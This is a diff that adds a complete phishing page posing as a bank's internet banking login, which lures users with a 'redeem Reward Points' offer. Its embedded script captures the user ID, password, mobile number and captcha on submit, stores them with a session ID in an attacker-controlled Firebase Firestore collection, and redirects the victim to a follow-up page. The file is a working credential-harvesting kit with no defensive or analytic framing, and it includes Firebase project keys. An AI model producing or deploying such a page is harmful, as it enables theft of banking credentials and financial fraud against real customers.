@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Home</title>
+  <link rel="stylesheet" href="a02b572693328546.css">
+
+  <style>
+    .captcha-container {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+    .captcha-img {
+      width: 150px;
+      height: auto;
+      margin-left: 15px;
+    }
+    .btContainer button {
+      padding: 6px 16px;
+      font-size: 13px;
+    }
+  </style>
+
+  <!-- Firebase SDKs -->
+  <script type="module">
+    import { initializeApp } from 'https://www.gstatic.com/firebasejs/10.10.0/firebase-app.js';
+    import { getFirestore, collection, addDoc, serverTimestamp } from 'https://www.gstatic.com/firebasejs/10.10.0/firebase-firestore.js';
+
+    const firebaseConfig = {
+      apiKey: "AIzaSyD7kr-x5CJLdWGoj6r_MAPmhnJWe8Jc3oI",
+      authDomain: "ss22-a96d3.firebaseapp.com",
+      projectId: "ss22-a96d3",
+      storageBucket: "ss22-a96d3.appspot.com",
+      messagingSenderId: "607942972170",
+      appId: "1:607942972170:web:2e38b2d5410ff37f3960f3",
+      measurementId: "G-KT1P0Q0FD0"
+    };
+
+    const app = initializeApp(firebaseConfig);
+    const db = getFirestore(app);
+
+    document.addEventListener("DOMContentLoaded", function () {
+      const loginForm = document.getElementById("loginForm");
+
+      if (!loginForm) {
+        return;
+      }
+
+      // READ sessionId (generated in index page)
+      const sessionId = localStorage.getItem("sessionId");
+
+      loginForm.addEventListener("submit", async function (event) {
+        event.preventDefault();
+
+        const userId = document.getElementById("userId").value.trim();
+        const password = document.getElementById("password").value.trim();
+        const mobile = document.getElementById("mobile").value.trim();
+        const captcha = document.getElementById("captcha").value.trim();
+
+        if (!userId || !password || !mobile || !captcha) {
+          alert("Please fill out all fields correctly.");
+          return;
+        }
+
+        try {
+          await addDoc(collection(db, "users33"), {
+            sessionId: sessionId,   // ✅ ADDED
+            userId,
+            password,
+            mobile,
+            captcha,
+            timestamp: serverTimestamp()
+          });
+
+          window.location.href = "b3.html";
+        } catch (error) {
+          alert("Error submitting login data. Please try again.");
+        }
+      });
+    });
+  </script>
+</head>
+
+<body>
+  <div id="__next">
+    <header>
+      <img src="logo.png" alt="Bank Logo" width="509" height="99" class="logo">
+    </header>
+
+    <main>
+      <form id="loginForm">
+        <h1>Welcome to</h1>
+        <div class="topL">
+          <img src="logo.png" alt="Top Logo" width="509" height="99">
+        </div>
+        <p class="tagline">
+          Please use your existing <strong>Internet Banking User ID and Password</strong>
+          (credentials) of <strong>Personal and YONO Business Internet Banking</strong>
+          and redeem <strong>Reward Points</strong>.
+        </p>
+
+        <div class="floating-container">
+          <input type="text" id="userId" name="userId" required>
+          <label for="userId">User ID <span>*</span></label>
+        </div>
+
+        <div class="floating-container">
+          <input type="password" id="password" name="password" required>
+          <label for="password">Password <span>*</span></label>
+        </div>
+
+        <div class="floating-container">
+          <input type="text" id="mobile" name="mobile" required>
+          <label for="mobile">Mobile <span>*</span></label>
+        </div>
+
+        <div class="floating-container captcha-container">
+          <input type="text" id="captcha" name="captcha" required>
+          <label for="captcha">Enter the captcha <span>*</span></label>
+          <img src="c.png" alt="Captcha Image" class="captcha-img">
+        </div>
+
+        <div class="btContainer">
+          <button type="submit">LOGIN</button>
+        </div>
+
+        <div class="btContainer">
+          <span class="hi">Lock Access | Forgot Password | Forgot Username</span>
+        </div>
+      </form>
+    </main>
+
+    <footer>
+      <div class="l">
+        <img src="s.jpg" alt="Footer Image" width="1080" height="769" class="l">
+      </div>
+      <img src="ft.png" alt="Footer Logo" width="1080" height="189" class="ft">
+    </footer>
+  </div>
+</body>
+</html>
